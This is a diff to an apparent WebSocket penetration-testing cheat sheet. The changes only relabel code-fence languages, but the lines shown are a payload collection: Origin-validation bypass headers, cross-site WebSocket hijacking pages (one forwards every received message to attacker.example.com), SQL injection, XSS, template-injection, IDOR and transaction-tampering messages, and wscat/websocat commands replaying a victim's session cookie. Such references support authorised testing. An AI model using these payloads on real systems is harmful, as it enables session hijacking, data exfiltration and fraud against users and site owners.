@@ -40,7 +40,7 @@ WebSockets establish a persistent bidirectional connection after an HTTP handsha
 <summary>Handshake &amp; Origin Validation</summary>
 
 {% code title="RFC 6455 client handshake" overflow="wrap" %}
-```text
+```http
 GET /chat HTTP/1.1
 Host: target.example.com
 Upgrade: websocket
@@ -52,25 +52,25 @@ Origin: https://target.example.com
 {% endcode %}
 
 {% code title="Origin allowlist test" overflow="wrap" %}
-```text
+```http
 Origin: https://attacker.example.com
 ```
 {% endcode %}
 
 {% code title="Origin regex / suffix bypass" overflow="wrap" %}
-```text
+```http
 Origin: https://target.example.com.attacker.example.com
 ```
 {% endcode %}
 
 {% code title="Origin substring bypass" overflow="wrap" %}
-```text
+```http
 Origin: https://eviltarget.example.com
 ```
 {% endcode %}
 
 {% code title="Null/absent Origin handling" overflow="wrap" %}
-```text
+```http
 GET /chat HTTP/1.1
 Host: target.example.com
 Upgrade: websocket
@@ -81,7 +81,7 @@ Sec-WebSocket-Version: 13
 {% endcode %}
 
 {% code title="Sandboxed-iframe origin" overflow="wrap" %}
-```text
+```http
 Origin: null
 ```
 {% endcode %}
@@ -93,7 +93,7 @@ Origin: null
 <summary>Cross-Site WebSocket Hijacking (CSWSH)</summary>
 
 {% code title="Cookie-authenticated WS, no Origin check" overflow="wrap" %}
-```text
+```html
 <script>
   var ws = new WebSocket('wss://target.example.com/chat');
   ws.onopen = function () { ws.send('READY'); };
@@ -105,7 +105,7 @@ Origin: null
 {% endcode %}
 
 {% code title="Data exfiltration via hijacked socket" overflow="wrap" %}
-```text
+```html
 <script>
   var ws = new WebSocket('wss://target.example.com/chat');
   ws.onopen = function () {
@@ -119,7 +119,7 @@ Origin: null
 {% endcode %}
 
 {% code title="Node.js ws library" overflow="wrap" %}
-```text
+```javascript
 const WebSocket = require('ws');
 const ws = new WebSocket('wss://target.example.com/chat', {
   headers: { Cookie: 'session=VICTIM_SESSION_COOKIE', Origin: 'https://attacker.example.com' }
@@ -130,13 +130,13 @@ ws.on('message', d => console.log('RECV:', d.toString()));
 {% endcode %}
 
 {% code title="Origin: null exploitation" overflow="wrap" %}
-```text
+```html
 <iframe sandbox="allow-scripts" srcdoc="&lt;script&gt;new WebSocket('wss://target.example.com/chat').onmessage=e=&gt;top.postMessage(e.data,'*')&lt;/script&gt;"></iframe>
 ```
 {% endcode %}
 
 {% code title="Token-in-query auth" overflow="wrap" %}
-```text
+```html
 <script>
   var ws = new WebSocket('wss://target.example.com/chat?token=' + (new URLSearchParams(location.search)).get('t'));
   ws.onmessage = e => fetch('//attacker.example.com/x?d=' + encodeURIComponent(e.data));
@@ -151,37 +151,37 @@ ws.on('message', d => console.log('RECV:', d.toString()));
 <summary>Authentication &amp; Message Injection</summary>
 
 {% code title="SQLi via WS message body" overflow="wrap" %}
-```text
+```json
 {"action":"auth","token":"' OR '1'='1"}
 ```
 {% endcode %}
 
 {% code title="DOM XSS via broadcast message" overflow="wrap" %}
-```text
+```json
 {"action":"setUser","username":"<img src=x onerror=alert(document.cookie)>"}
 ```
 {% endcode %}
 
 {% code title="Authorization test (IDOR)" overflow="wrap" %}
-```text
+```json
 {"action":"getProfile","userId":1337}
 ```
 {% endcode %}
 
 {% code title="Per-message authZ / privesc" overflow="wrap" %}
-```text
+```json
 {"action":"admin.deleteUser","userId":42}
 ```
 {% endcode %}
 
 {% code title="Auth bypass over WS" overflow="wrap" %}
-```text
+```json
 {"username":"admin","password":"' OR 1=1-- -","action":"login"}
 ```
 {% endcode %}
 
 {% code title="Pub/sub channel authorization" overflow="wrap" %}
-```text
+```json
 {"action":"subscribe","channel":"../admin/notifications"}
 ```
 {% endcode %}
@@ -193,25 +193,25 @@ ws.on('message', d => console.log('RECV:', d.toString()));
 <summary>Message Tampering &amp; Protocol Abuse</summary>
 
 {% code title="Business-logic tampering" overflow="wrap" %}
-```text
+```json
 {"action":"transfer","from":"victim","to":"attacker","amount":0.01}
 ```
 {% endcode %}
 
 {% code title="Mass-assignment / price tampering" overflow="wrap" %}
-```text
+```json
 {"action":"updateCart","itemId":99,"price":0.00}
 ```
 {% endcode %}
 
 {% code title="Format-string / fuzzing" overflow="wrap" %}
-```text
+```json
 {"action":"message","text":"%n%n%n%s%s%s"}
 ```
 {% endcode %}
 
 {% code title="SSTI via WS message" overflow="wrap" %}
-```text
+```json
 {"action":"render","template":"${7*7}"}
 ```
 {% endcode %}
@@ -223,7 +223,7 @@ AAAAAAAAAA...(large payload, e.g. 10MB single frame)
 {% endcode %}
 
 {% code title="Protocol conformance fuzzing" overflow="wrap" %}
-```text
+```json
 {"action":"ping","data":"\ud800"}
 ```
 {% endcode %}
@@ -235,19 +235,19 @@ AAAAAAAAAA...(large payload, e.g. 10MB single frame)
 <summary>Tooling — wscat &amp; Burp Suite</summary>
 
 {% code title="wscat interactive client" overflow="wrap" %}
-```text
+```bash
 wscat -c wss://target.example.com/chat -H "Origin: https://attacker.example.com" -H "Cookie: session=VICTIM_SESSION"
 ```
 {% endcode %}
 
 {% code title="wscat scripted single message" overflow="wrap" %}
-```text
+```bash
 wscat -c wss://target.example.com/chat --no-check -x '{"action":"whoami"}'
 ```
 {% endcode %}
 
 {% code title="websocat CLI" overflow="wrap" %}
-```text
+```bash
 websocat -H='Origin: https://attacker.example.com' wss://target.example.com/chat
 ```
 {% endcode %}
